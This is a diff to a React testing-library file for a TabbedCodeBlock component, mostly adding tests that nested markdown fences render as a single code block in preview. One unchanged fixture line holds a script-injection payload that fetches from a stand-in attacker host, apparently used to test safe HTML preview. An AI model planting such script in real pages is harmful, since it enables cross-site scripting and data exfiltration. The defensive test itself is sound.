@@ -1,6 +1,9 @@
-import { fireEvent, render, screen, waitFor } from '@testing-library/react';
+import { act, fireEvent, render, screen, waitFor } from '@testing-library/react';
 import '@testing-library/jest-dom';
 import { TabbedCodeBlock } from '../TabbedCodeBlock';
+import * as smd from '@/utils/smd';
+import { customRenderer } from '@/utils/markdownRenderer';
+import { processNestedCodeBlocks } from '@/utils/markdownUtils';
 
 const HTML = '<script>fetch("https://attacker.example/")</script><h1>Hi</h1>';
 
@@ -61,8 +64,8 @@ describe('TabbedCodeBlock HTML preview', () => {
 });
 
 describe('TabbedCodeBlock markdown preview nested fences', () => {
-  it('keeps nested fences inside the outer markdown block', async () => {
-    render(
+  it('also handles raw document content before chat preprocessing', async () => {
+    const { container } = render(
       <TabbedCodeBlock
         language="markdown"
         codeText={nestedMarkdown}
@@ -70,17 +73,47 @@ describe('TabbedCodeBlock markdown preview nested fences', () => {
       />
     );
     fireEvent.click(screen.getByRole('button', { name: /preview/i }));
-
-    const preview = document.querySelector('.preview-content');
-    expect(preview).toBeTruthy();
+    const preview = container.querySelector('.preview-content');
     await waitFor(() => expect(preview).toHaveTextContent('After the report.'));
-    const codeBlocks = [...preview!.querySelectorAll('pre')].filter(
-      (pre) => !pre.parentElement?.closest('pre')
+    expect(preview!.querySelectorAll('pre')).toHaveLength(1);
+    expect(preview!.querySelector('pre > code')?.textContent).toBe(
+      '# Bug report\n\n```python\nprint("inner")\n```\n\nText after the inner block.'
     );
-    const outer = codeBlocks.find((pre) => pre.textContent?.includes('# Bug report'));
-    expect(outer).toBeDefined();
-    expect(outer!.textContent).toContain('print("inner")');
-    expect(outer!.textContent).toContain('Text after the inner block.');
-    expect(outer!.textContent).not.toContain('After the report.');
+    expect(preview!.querySelector('pre')).not.toHaveTextContent('After the report.');
   });
+
+  it.each(['md', 'markdown'])(
+    'previews the document extracted by the chat renderer from a %s fence',
+    async (language) => {
+      const { container } = render(<div />);
+      // ChatMessage preprocesses the full message, then the renderer extracts
+      // codeText and mounts TabbedCodeBlock. Do not pass synthetic props directly.
+      const message = `\`\`\`${language}\n${nestedMarkdown}\n\`\`\``;
+      await act(async () => {
+        const parser = smd.parser(
+          customRenderer(container.firstElementChild as HTMLElement, false, true)
+        );
+        smd.parser_write(parser, processNestedCodeBlocks(message).processedContent);
+        smd.parser_end(parser);
+      });
+      fireEvent.click(screen.getByRole('button', { name: /preview/i }));
+
+      const preview = container.querySelector('.preview-content');
+      await waitFor(() => expect(preview).toHaveTextContent('After the report.'));
+      // One plain pre > code, not sibling/nested blocks or parsed headings.
+      expect(preview!.querySelectorAll('pre')).toHaveLength(1);
+      const outer = preview!.querySelector('pre')!;
+      expect(outer.children).toHaveLength(1);
+      expect(outer.firstElementChild?.tagName).toBe('CODE');
+      expect(outer.querySelector('code')?.textContent).toBe(
+        '# Bug report\n\n```python\nprint("inner")\n```\n\nText after the inner block.'
+      );
+      expect(preview!.querySelector('h1')).toBeNull();
+      const after = [...preview!.querySelectorAll('p')].find(
+        (p) => p.textContent === 'After the report.'
+      );
+      expect(after).toBeDefined();
+      expect(after!.closest('pre')).toBeNull();
+    }
+  );
 });
